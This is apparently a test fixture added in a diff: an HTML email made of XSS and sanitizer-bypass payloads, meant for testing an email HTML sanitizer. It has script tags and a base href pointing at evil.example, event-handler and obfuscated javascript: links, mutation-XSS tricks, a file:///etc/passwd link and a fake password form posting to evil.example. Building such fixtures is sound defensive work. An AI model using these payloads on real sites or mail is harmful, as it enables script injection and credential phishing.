@@ -1,0 +1,15 @@
+From: Pat Doe <pat@a.example>
+To: Sam Roe <sam@b.example>
+Date: Thu, 03 Dec 2026 10:15:00 +0530
+Message-ID: <bad-scripts@a.example>
+MIME-Version: 1.0
+Subject: Bad
+Content-Type: text/html; charset=utf-8
+
+<html><head><base href="https://evil.example/"><meta http-equiv="refresh" content="0;url=https://evil.example/"><script src="https://evil.example/a.js"></script><title>T</title></head>
+<body onload="alert(1)"><p onclick="alert(1)">Kept words</p><script>alert(2)</script><SCRIPT/XSS SRC="https://evil.example/x.js"></SCRIPT><iframe src="https://evil.example/f"></iframe><object data="https://evil.example/o"></object><embed src="https://evil.example/e">
+<form action="https://evil.example/login"><label>Password</label><input type="password" name="p"><button>Sign in</button><textarea>x</textarea><select><option>one</option></select></form>
+<svg onload="alert(3)"><a xlink:href="javascript:alert(4)"><text>svg words</text></a></svg><math><mtext><img src=x onerror=alert(5)></mtext></math>
+<a href="javascript:alert(6)">one</a> <a href="java&#x0A;script:alert(7)">two</a> <a href=" &#14; javascript:alert(8)">three</a> <a href="data:text/html,<script>alert(9)</script>">four</a> <a href="vbscript:x">five</a> <a href="file:///etc/passwd">six</a> <a href="/relative">seven</a>
+<img src="x" onerror="alert(10)"><img src="javascript:alert(11)"><img src="data:image/svg+xml;base64,PHN2Zz48L3N2Zz4="><video src="https://evil.example/v"></video><noscript><p title="</noscript><img src=x onerror=alert(12)>">n</p></noscript>
+<style><!--</style><img src=x onerror=alert(13)>--></style><template><p>in a template</p></template><!--[if mso]><p>only word</p><![endif]--><![if !mso]><p>everyone else</p><![endif]></body></html>
